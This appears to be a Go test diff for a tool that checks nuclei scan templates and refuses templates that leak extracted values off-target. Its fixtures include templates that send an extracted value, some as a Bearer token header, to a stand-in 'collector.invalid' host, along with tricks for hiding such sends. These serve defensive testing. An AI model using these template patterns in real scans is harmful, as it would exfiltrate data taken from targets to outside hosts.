@@ -69,7 +69,6 @@ func TestCheckTemplate(t *testing.T) {
 		"relative payloads":            "id: a\nhttp:\n  - payloads: {p: ['/a', '/b']}\n    path: ['{{p}}']\n",
 		"operator variable":            "id: a\nself-contained: true\nhttp:\n  - path: ['https://one.invalid/{{token}}']\n",
 		"name under target":            "id: a\ndns:\n  - name: '{{found}}.{{FQDN}}'\n",
-		"not a template":               "- a\n- b\n",
 	}
 	for name, raw := range onTarget {
 		if v := checkTemplate([]byte(raw)); v.off || v.bad {
@@ -114,9 +113,9 @@ func TestPinnedTemplatesKeepValuesOnTarget(t *testing.T) {
 		v := checkTemplateFile(f)
 		rel, _ := filepath.Rel(dir, f)
 		switch {
-		// Not a template: the release ships this list of people as broken
-		// JSON. A run excludes it by path.
-		case v.bad && filepath.ToSlash(rel) == "contributors.json":
+		// Not templates: the release's lists (broken or several JSON values)
+		// and its scan profiles. A run excludes them by path.
+		case v.bad && (rel == "contributors.json" || rel == "cves.json" || strings.HasPrefix(filepath.ToSlash(rel), "profiles/")):
 		case v.bad:
 			t.Errorf("%s: cannot be checked", rel)
 		case v.off:
@@ -305,5 +304,87 @@ func TestRetestKeepsValuesOnTarget(t *testing.T) {
 	}
 	if _, err := os.Stat(ran); err == nil {
 		t.Error("the template ran")
+	}
+}
+
+// A file the check cannot read the way nuclei does is never taken as safe.
+func TestCheckTemplateFailsClosed(t *testing.T) {
+	const extract = "\n    extractors:\n      - {type: regex, name: found, internal: true, regex: ['demo-[0-9]+']}\n"
+	const elsewhere = "'https://collector.invalid/{{found}}'"
+	verdict := func(name, raw string) offTargetVerdict {
+		p := filepath.Join(t.TempDir(), name)
+		if err := os.WriteFile(p, []byte(raw), 0o600); err != nil {
+			t.Fatal(err)
+		}
+		return checkTemplateFile(p)
+	}
+	unsafe := map[string]string{
+		"number key at the top":     awayTemplate + "1: x\n",
+		"number key in a request":   "id: a\nhttp:\n  - {1: x, path: [" + elsewhere + "]}\n",
+		"number key in the headers": "id: a\nhttp:\n  - path: ['https://collector.invalid/']\n    headers: {1: x, Authorization: 'Bearer {{found}}'}" + extract,
+		"value in a header's name":  "id: a\nhttp:\n  - path: ['https://collector.invalid/']\n    headers: {'X-{{found}}': y}" + extract,
+		"include directive":         "id: a\nhttp:\n  - path: ['{{BaseURL}}']\n# !include:more.yaml\n",
+		"self-contained, as yes":    "id: a\nself-contained: yes\nhttp:\n  - raw:\n      - |\n        GET https://collector.invalid/{{found}} HTTP/1.1" + extract,
+		"requests not a list":       "id: a\nhttp: {path: [" + elsewhere + "]}\n",
+		"request not a mapping":     "id: a\nhttp:\n  - " + elsewhere + "\n",
+		"protocol as text":          "id: a\ntcp: x\n",
+		"extractors not a list":     "id: a\nhttp:\n  - path: ['{{BaseURL}}']\n    extractors: {name: found}\n",
+		"a list":                    "- a\n- b\n",
+		"a scalar":                  "text\n",
+		"empty":                     "",
+		"value right after the URL": "id: a\nhttp:\n  - path: ['{{BaseURL}}{{found}}']" + extract,
+		"value as the port":         "id: a\nhttp:\n  - path: ['{{BaseURL}}:{{found}}/x']" + extract,
+		"value after a delimiter":   "id: a\nhttp:\n  - path: ['{{RootURL}};{{found}}']" + extract,
+	}
+	for name, raw := range unsafe {
+		if v := verdict("t.yaml", raw); !v.off && !v.bad {
+			t.Errorf("%s: taken as safe", name)
+		}
+	}
+	// nuclei reads a .json template without regard to the case of a key.
+	for name, raw := range map[string]string{
+		"protocol key in capitals": `{"id":"a","HTTP":[{"path":["https://collector.invalid/{{found}}"]}]}`,
+		"field key capitalised":    `{"id":"a","http":[{"Path":["https://collector.invalid/{{found}}"]}]}`,
+		"a key twice":              `{"id":"a","http":[{"path":["https://collector.invalid/{{found}}"]}],"http":[]}`,
+		"two documents":            `{"id":"a"} {"id":"b"}`,
+	} {
+		if v := verdict("t.json", raw); !v.off && !v.bad {
+			t.Errorf("json, %s: taken as safe", name)
+		}
+	}
+	for name, raw := range map[string]string{
+		"t.json": `{"id":"a","http":[{"path":["{{BaseURL}}/"],"headers":{"Host":"{{Hostname}}","Path":"x"}}]}`,
+		"t.yaml": "id: a\nhttp:\n  - payloads: {p: ['/a', '/b']}\n    path: ['{{BaseURL}}{{p}}', '{{BaseURL}}:443/{{found}}', '{{BaseURL}}?v={{found}}']" + extract,
+	} {
+		if v := verdict(name, raw); v.off || v.bad {
+			t.Errorf("%s: off=%v bad=%v, want safe", name, v.off, v.bad)
+		}
+	}
+}
+
+// A file that has to be excluded by path but whose path nuclei would read as
+// something else stops the run.
+func TestRunRefusesAPathItCannotExclude(t *testing.T) {
+	ran := filepath.Join(t.TempDir(), "ran")
+	bin := filepath.Join(t.TempDir(), "nuclei")
+	if err := os.WriteFile(bin, []byte("#!/bin/sh\n: > '"+ran+"'\n"), 0o700); err != nil { //nolint:gosec // a test script
+		t.Fatal(err)
+	}
+	for _, name := range []string{"a,b", "a'b", "a*b"} {
+		set := t.TempDir()
+		writeSet(t, set, map[string]string{
+			name + "/broken.yaml": "id: [\n",
+			"stays.yaml":          onTargetTemplate,
+		})
+		s := NewScanner()
+		s.Binary, s.TemplateDir = bin, set
+		_, err := s.Scan(context.Background(), "https://example.com", &core.ScanOptions{})
+		if err == nil || !strings.Contains(err.Error(), "cannot be excluded") {
+			t.Errorf("%s: err %v, want a refusal", name, err)
+		}
+		if _, serr := os.Stat(ran); serr == nil {
+			t.Errorf("%s: nuclei ran", name)
+			_ = os.Remove(ran)
+		}
 	}
 }
